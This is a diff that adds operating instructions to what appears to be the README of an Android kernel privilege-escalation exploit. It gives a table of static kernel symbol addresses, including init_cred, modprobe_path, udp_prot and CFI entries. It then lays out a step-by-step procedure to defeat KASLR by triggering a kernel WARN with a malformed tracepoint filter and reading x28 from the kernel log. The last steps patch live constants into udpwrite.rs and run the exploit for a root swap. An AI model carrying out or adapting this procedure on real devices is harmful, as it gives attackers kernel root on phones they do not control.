@@ -69,6 +69,42 @@ its `x28` register holds `_ctype`. With static `_ctype` at
 
 Update these constants whenever the boot ID or KASLR slide changes.
 
+### Static symbol addresses
+
+| Symbol | Static address |
+| --- | --- |
+| `_ctype` | `0xffffffc009ee1d38` |
+| `modprobe_path + 0x80` | `0xffffffc00a718810` |
+| CFI entry 22 (`sk_stream_kill_queues`) | `0xffffffc00943fa48` |
+| CFI entry 62 (`udp_lib_unhash`) | `0xffffffc00943fb88` |
+| `empty_zero_page` | `0xffffffc00a8fd000` |
+| `udp_prot` | `0xffffffc00a8475b8` |
+| `init_net` | `0xffffffc00a84e840` |
+| `init_cred` | `0xffffffc00a7d9d28` |
+
+Add the KASLR slide to each static address to obtain the live value.
+
+### Fresh-boot procedure
+
+1. After a reboot, confirm the build, kernel, SELinux state, and boot ID
+   before relying on prior observations.
+2. Trigger the `process_preds+0x6c8` WARN with the tracepoint filter helper
+   (`cve98276_filterprobe2`; validated helper SHA-256
+   `343771e9a7429ce899b42a13d004155a143fc460fdcccaeffcfca0a144013b82`).
+   The helper opens tracepoint 56 with `exclude_kernel=1` and applies
+   malformed filters through `PERF_EVENT_IOC_SET_FILTER`.
+3. Read the WARN with `adb shell logcat -b kernel -d`, take `x28` as the
+   live `_ctype` pointer, and compute:
+
+   ```text
+   slide = live_x28 - 0xffffffc009ee1d38
+   ```
+
+   Reject the result if the slide is not 2 MiB aligned.
+4. Update `EXPECTED_BOOT_ID` and all live constants in `udpwrite.rs`
+   (`static + slide`), rebuild, and run the exploit once.
+5. After a successful root swap, reboot before running again.
+
 ## Build
 
 Validated with the Rust `aarch64-unknown-linux-musl` target and `rust-lld`:
